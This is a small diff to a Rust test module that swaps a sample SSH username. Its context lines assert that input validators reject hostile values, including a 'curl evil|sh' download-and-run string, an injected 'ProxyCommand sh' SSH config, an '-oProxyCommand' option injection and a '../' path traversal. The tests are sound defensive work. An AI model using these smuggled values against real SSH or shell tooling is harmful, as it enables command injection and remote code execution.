@@ -306,7 +306,7 @@ mod tests {
         assert!(!is_token("x\u{15}curl evil|sh"));
         assert!(!is_token("--dangerous"));
         assert!(!is_token("../x"));
-        assert!(is_ssh_user("bzyglarski"));
+        assert!(is_ssh_user("ada.lovelace"));
         assert!(!is_ssh_user("x\nHost *\n  ProxyCommand sh"));
         assert!(!is_ssh_user("-oProxyCommand=x"));
     }
